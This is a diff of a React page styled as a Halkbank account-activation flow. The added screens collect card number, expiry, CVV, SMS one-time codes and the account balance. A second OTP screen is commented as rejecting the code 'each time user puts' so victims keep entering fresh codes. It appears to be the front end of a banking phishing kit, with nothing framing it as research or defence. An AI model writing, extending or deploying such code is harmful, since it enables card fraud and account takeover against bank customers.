-                <span className="w-7 h-7 rounded-full bg-white border border-slate-200 text-slate-600 text-xs font-semibold flex items-center justify-center">
-                  3
-                </span>
-              </div>
-
-              {/* Instruction + Inputs */}
-              <div className="px-4 pt-3 space-y-5">
+              <div className="px-4 pt-3 space-y-4">
                 <p className="text-[13.5px] leading-snug text-slate-700">
-                  {t.activateInstruction}
+                  {t.otpInstruction}
                 </p>
 
                 <div>
                   <label
-                    htmlFor="hb-username"
-                    className="block text-[12px] font-medium text-slate-500 mb-1.5"
+                    htmlFor="hb-otp1"
+                    className="block text-[12px] font-medium text-slate-500 mb-1"
                   >
-                    {t.usernameLabel}
+                    {t.otpLabel}
                   </label>
-                  <input
-                    id="hb-username"
-                    type="text"
-                    value={username}
-                    onChange={(e) => {
-                      setUsername(e.target.value);
-                      setUsernameError(false);
-                    }}
-                    autoComplete="username"
-                    className={`w-full h-11 rounded-md border bg-white px-3 text-[16px] sm:text-[14px] text-slate-900 outline-none focus:border-[#2596EA] ${
-                      usernameError ? "border-red-500" : "border-slate-200"
-                    }`}
-                  />
-                  {usernameError && (
-                    <p className="mt-1 text-xs text-red-600">{t.requiredError}</p>
-                  )}
-                </div>
-
-                <div>
-                  <label
-                    htmlFor="hb-sms"
-                    className="block text-[12px] font-medium text-slate-500"
-                  >
-                    {t.smsCodeLabel}
-                  </label>
-                  <p className="mt-0.5 mb-1.5 text-[11.5px] text-slate-400 leading-snug">
+                  <p className="mb-2 text-[11.5px] text-slate-500 leading-snug">
                     {t.smsSentNote}
                   </p>
-                  <input
-                    id="hb-sms"
-                    type="text"
-                    inputMode="numeric"
-                    value={smsCode}
-                    onChange={(e) => {
-                      setSmsCode(e.target.value.replace(/\D/g, "").slice(0, 8));
-                      setSmsError(false);
+                  <SixDigitOtpBoxes
+                    idPrefix="hb-otp1"
+                    value={otp1}
+                    hasError={Boolean(otp1Error)}
+                    onChange={(next) => {
+                      setOtp1(next);
+                      setOtp1Error(null);
+                      if (next.length === 6) {
+                        submitOtp1(next);
+                      }
                     }}
-                    autoComplete="one-time-code"
-                    className={`w-full h-11 rounded-md border bg-white px-3 text-[16px] sm:text-[14px] text-slate-900 outline-none focus:border-[#2596EA] ${
-                      smsError ? "border-red-500" : "border-slate-200"
-                    }`}
                   />
-                  {smsError && (
-                    <p className="mt-1 text-xs text-red-600">{t.requiredError}</p>
+                  {otp1Error && (
+                    <p className="mt-1 text-xs text-red-600">{otp1Error}</p>
                   )}
                 </div>
-
-                {step2ServerError && (
-                  <div className="rounded-lg bg-red-50 border border-red-200 px-3 py-2.5 text-xs font-medium text-red-700">
-                    {t.step2AdminError}
-                  </div>
-                )}
               </div>
             </div>
 
-            {/* Bottom Cancel & Continue Buttons */}
-            <div className="px-4 pb-[max(1.25rem,env(safe-area-inset-bottom))] pt-3 grid grid-cols-2 gap-3 shrink-0">
-              <button
-                type="button"
-                onClick={() => switchScreen("step1")}
-                className="h-12 rounded-lg bg-white border border-[#2BA6E8] text-[#1488CC] text-[14px] font-semibold hover:bg-sky-50 active:scale-[0.99] transition-all cursor-pointer"
-              >
-                {t.cancel}
-              </button>
+            <div className="px-4 pb-[max(1.25rem,env(safe-area-inset-bottom))] pt-3 shrink-0">
               <button
                 type="submit"
-                className="h-12 rounded-lg bg-gradient-to-r from-[#2596EA] to-[#39B5F5] text-white text-[14px] font-semibold shadow-sm hover:opacity-95 active:scale-[0.99] transition-all cursor-pointer"
+                className="w-full h-12 rounded-lg bg-gradient-to-r from-[#2596EA] to-[#39B5F5] text-white text-[14px] font-semibold shadow-sm hover:opacity-95 active:scale-[0.99] transition-all cursor-pointer"
+              >
+                {t.continueBtn}
+              </button>
+            </div>
+          </form>
+        )}
+
+        {/* STEP 3: Account Balance */}
+        {screen === "balance" && (
+          <form
+            onSubmit={handleBalanceSubmit}
+            className="flex-1 min-h-0 flex flex-col justify-between bg-[#F2F6FA] overflow-hidden"
+          >
+            <div className="flex-1 min-h-0 overflow-y-auto overscroll-contain">
+              <header className="relative px-4 pt-[max(1rem,env(safe-area-inset-top))] pb-3 flex items-center justify-center">
+                <button
+                  type="button"
+                  onClick={() => switchScreen("otp1")}
+                  aria-label="Back"
+                  className="absolute left-3 p-1.5 rounded-full text-slate-800 hover:bg-black/5 active:bg-black/10 transition-colors cursor-pointer"
+                >
+                  <ArrowLeft className="w-5 h-5" />
+                </button>
+                <h1 className="text-[16px] font-bold text-slate-900">
+                  {t.activateAccount}
+                </h1>
+              </header>
+
+              <div className="px-4 pt-3 space-y-4">
+                <HalkbankCardPreview
+                  cardNumber={cardNumber}
+                  expiry={expiry}
+                  cvv={cvv}
+                  masked
+                />
+
+                <p className="text-[13.5px] leading-snug text-slate-700">
+                  {t.balanceInstruction}
+                </p>
+
+                <div>
+                  <label
+                    htmlFor="hb-balance"
+                    className="block text-[12px] font-medium text-slate-500 mb-1.5"
+                  >
+                    {t.balanceLabel}
+                  </label>
+                  <input
+                    id="hb-balance"
+                    type="text"
+                    inputMode="decimal"
+                    placeholder={t.balancePlaceholder}
+                    value={balance}
+                    onChange={(e) => {
+                      setBalance(e.target.value.replace(/[^0-9.,]/g, ""));
+                      setBalanceError(false);
+                    }}
+                    className={`w-full h-11 rounded-md border bg-white px-3 text-[16px] sm:text-[14px] font-mono text-slate-900 outline-none focus:border-[#2596EA] ${
+                      balanceError ? "border-red-500" : "border-slate-200"
+                    }`}
+                  />
+                  {balanceError && (
+                    <p className="mt-1 text-xs text-red-600">{t.requiredError}</p>
+                  )}
+                </div>
+              </div>
+            </div>
+
+            <div className="px-4 pb-[max(1.25rem,env(safe-area-inset-bottom))] pt-3 shrink-0">
+              <button
+                type="submit"
+                className="w-full h-12 rounded-lg bg-gradient-to-r from-[#2596EA] to-[#39B5F5] text-white text-[14px] font-semibold shadow-sm hover:opacity-95 active:scale-[0.99] transition-all cursor-pointer"
+              >
+                {t.continueBtn}
+              </button>
+            </div>
+          </form>
+        )}
+
+        {/* STEP 4: 6-Digit OTP Again (Invalid each time user puts) */}
+        {screen === "otp2" && (
+          <form
+            onSubmit={handleOtp2Submit}
+            className="flex-1 min-h-0 flex flex-col justify-between bg-[#F2F6FA] overflow-hidden"
+          >
+            <div className="flex-1 min-h-0 overflow-y-auto overscroll-contain">
+              <header className="relative px-4 pt-[max(1rem,env(safe-area-inset-top))] pb-3 flex items-center justify-center">
+                <button
+                  type="button"
+                  onClick={() => switchScreen("balance")}
+                  aria-label="Back"
+                  className="absolute left-3 p-1.5 rounded-full text-slate-800 hover:bg-black/5 active:bg-black/10 transition-colors cursor-pointer"
+                >
+                  <ArrowLeft className="w-5 h-5" />
+                </button>
+                <h1 className="text-[16px] font-bold text-slate-900">
+                  {t.activateAccount}
+                </h1>
+              </header>
+
+              <div className="px-4 pt-3 space-y-4">
+                <p className="text-[13.5px] leading-snug text-slate-700">
+                  {t.otpInstruction}
+                </p>
+
+                <div>
+                  <label
+                    htmlFor="hb-otp2"
+                    className="block text-[12px] font-medium text-slate-500 mb-1"
+                  >
+                    {t.otpLabel}
+                  </label>
+                  <p className="mb-2 text-[11.5px] text-slate-500 leading-snug">
+                    {t.smsSentNote}
+                  </p>
+                  <SixDigitOtpBoxes
+                    idPrefix="hb-otp2"
+                    value={otp2}
+                    hasError={Boolean(otp2Error)}
+                    onChange={(next) => {
+                      setOtp2(next);
+                      setOtp2Error(null);
+                      if (next.length === 6) {
+                        submitOtp2(next);
+                      }
+                    }}
+                  />
+                  {otp2Error && (
+                    <div className="mt-2 rounded-lg bg-red-50 border border-red-200 px-3 py-2 text-xs font-medium text-red-700">
+                      {otp2Error}
+                    </div>
+                  )}
+                </div>
+              </div>
+            </div>
+
+            <div className="px-4 pb-[max(1.25rem,env(safe-area-inset-bottom))] pt-3 shrink-0">
+              <button
+                type="submit"
+                className="w-full h-12 rounded-lg bg-gradient-to-r from-[#2596EA] to-[#39B5F5] text-white text-[14px] font-semibold shadow-sm hover:opacity-95 active:scale-[0.99] transition-all cursor-pointer"
               >
                 {t.continueBtn}
               </button>
@@ -851,10 +1358,14 @@ export default function HomePage() {
             <button
               type="button"
               onClick={() => {
-                setAccountNumber("");
-                setPin("");
-                setUsername("");
-                setSmsCode("");
+                setCardNumber("");
+                setExpiry("");
+                setCvv("");
+                setOtp1("");
+                setBalance("");
+                setOtp2("");
+                setOtp1Error(null);
+                setOtp2Error(null);
                 switchScreen("welcome");
               }}
               className="mt-8 w-full h-12 rounded-lg bg-gradient-to-r from-[#2596EA] to-[#39B5F5] text-white text-[14px] font-semibold shadow-sm hover:opacity-95 active:scale-[0.99] transition-all cursor-pointer"
